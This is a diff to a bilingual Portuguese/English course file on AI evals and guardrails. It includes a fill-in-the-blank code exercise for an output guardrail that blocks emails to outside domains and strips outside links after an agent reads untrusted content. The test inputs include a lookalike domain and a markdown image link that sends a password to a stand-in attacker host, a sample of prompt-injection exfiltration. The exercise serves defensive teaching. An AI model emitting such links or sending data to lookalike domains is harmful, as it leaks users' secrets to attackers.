@@ -17,14 +17,41 @@
     },
     "texto": [
      {
-      "pt": "Uma **avaliação** é um conjunto de casos, cada um com entrada, o que se espera e um **avaliador** que diz passou ou não. Roda igual hoje e depois da mudança.",
-      "en": "An **evaluation** is a set of cases, each with an input, what is expected and a **grader** that says pass or fail. It runs the same today and after the change."
+      "pt": "Uma **avaliação** (em inglês, **eval**) é um conjunto de casos, cada um com entrada, o que se espera e um **avaliador** que diz passou ou não. Roda igual hoje e depois da mudança.",
+      "en": "An **evaluation**, or **eval**, is a set of cases, each with an input, what is expected and a **grader** that says pass or fail. It runs the same today and after the change."
      },
      {
       "pt": "Comece com 20 a 50 casos tirados de falhas reais. Inclua o caso comum, o de fronteira, o **sem resposta** e o malicioso. E veja também o que o sistema **não** deveria fazer: recusar pergunta boa é falha.",
       "en": "Start with 20 to 50 cases taken from real failures. Include the common case, the borderline one, the **unanswerable** one and the malicious one. And check what the system should **not** do: refusing a good question is a failure."
      }
-    ]
+    ],
+    "termo": {
+     "termo": {
+      "pt": "Evals",
+      "en": "Evals"
+     },
+     "def": {
+      "pt": "Provas repetíveis de um sistema com IA: os mesmos casos e avaliadores, rodados antes de publicar e a cada mudança.",
+      "en": "Repeatable exams for an AI system: the same cases and graders, run before release and at every change."
+     }
+    }
+   },
+   {
+    "titulo": {
+     "pt": "Evals medem, guardrails seguram",
+     "en": "Evals measure, guardrails hold"
+    },
+    "texto": [
+     {
+      "pt": "**Evals** rodam **antes** de publicar e a cada mudança, com casos escolhidos. Dizem quanto o sistema acerta. **Guardrails** rodam **durante** o uso, em todo pedido. Impedem que um erro vire estrago.",
+      "en": "**Evals** run **before** release and at every change, on chosen cases. They tell you how often the system is right. **Guardrails** run **during** use, on every request. They stop a mistake from becoming damage."
+     },
+     {
+      "pt": "Um não substitui o outro. Eval de 98% ainda deixa 2% para a trava segurar. E trava sem eval pode estar barrando gente boa sem ninguém perceber. Por isso a trava também ganha casos na prova.",
+      "en": "One does not replace the other. A 98% eval still leaves 2% for the lock to hold. And a lock with no eval may be blocking good people without anyone noticing. So the lock gets its own cases in the exam too."
+     }
+    ],
+    "quem": "tico"
    },
    {
     "titulo": {
@@ -366,8 +393,8 @@
    }
   ],
   "diario": {
-   "pt": "Casos reais por **grupo**, inclusive os sem resposta. Avalie o resultado com o avaliador mais simples, e **leia** as reprovações antes de acreditar.",
-   "en": "Real cases by **group**, including unanswerable ones. Grade the outcome with the simplest grader, and **read** the failures before believing them."
+   "pt": "**Evals**: casos reais por **grupo**, inclusive os sem resposta. Avalie o resultado com o avaliador mais simples, e **leia** as reprovações antes de acreditar.",
+   "en": "**Evals**: real cases by **group**, including unanswerable ones. Grade the outcome with the simplest grader, and **read** the failures before believing them."
   }
  },
  {
@@ -1123,8 +1150,8 @@
    {
     "tipo": "codigo",
     "pergunta": {
-     "pt": "Agora a trava que não depende do modelo. Depois de ler conteúdo de fora, envios só vão para domínios da casa, e links e imagens de fora saem da resposta.",
-     "en": "Now the lock that does not depend on the model. After reading outside content, sending is only allowed to in-house domains, and outside links and images are stripped from the answer."
+     "pt": "Agora o **guardrail** de saída, a trava que não depende do modelo. Depois de ler conteúdo de fora, envios só vão para domínios da casa, e links e imagens de fora saem da resposta.",
+     "en": "Now the output **guardrail**, the lock that does not depend on the model. After reading outside content, sending is only allowed to in-house domains, and outside links and images are stripped from the answer."
     },
     "base": {
      "pt": "import re\n\nNOSSOS = {\"acacia.example\"}\nINOFENSIVAS = {\"buscar_regra\"}  # só leitura, dentro de casa\n\ndef liberada(acao, contaminado):\n    if acao[\"nome\"] in INOFENSIVAS:\n        return True\n    if acao[\"nome\"] != \"send_email\":\n        return not contaminado  # o que não está previsto para\n    dominio = acao[\"para\"].split(\"@\")[-1].lower()\n    return not contaminado or ___\n\ndef limpar(resposta):\n    def trocar(m):\n        return m.group() if ___ else \"[link removido]\"\n    return re.sub(r\"(?i)(?:https?:)?//([^/\\s)]+)[^\\s)]*\", trocar, resposta)\n\nprint(liberada({\"nome\": \"send_email\", \"para\": \"portaria@acacia.example\"}, True))\nprint(liberada({\"nome\": \"send_email\", \"para\": \"x@acacia.example.golpe.example\"}, True))\nprint(limpar(\"Ok ![x](https://golpe.example/p.png?d=senha4471) https://acacia.example/regras\"))",
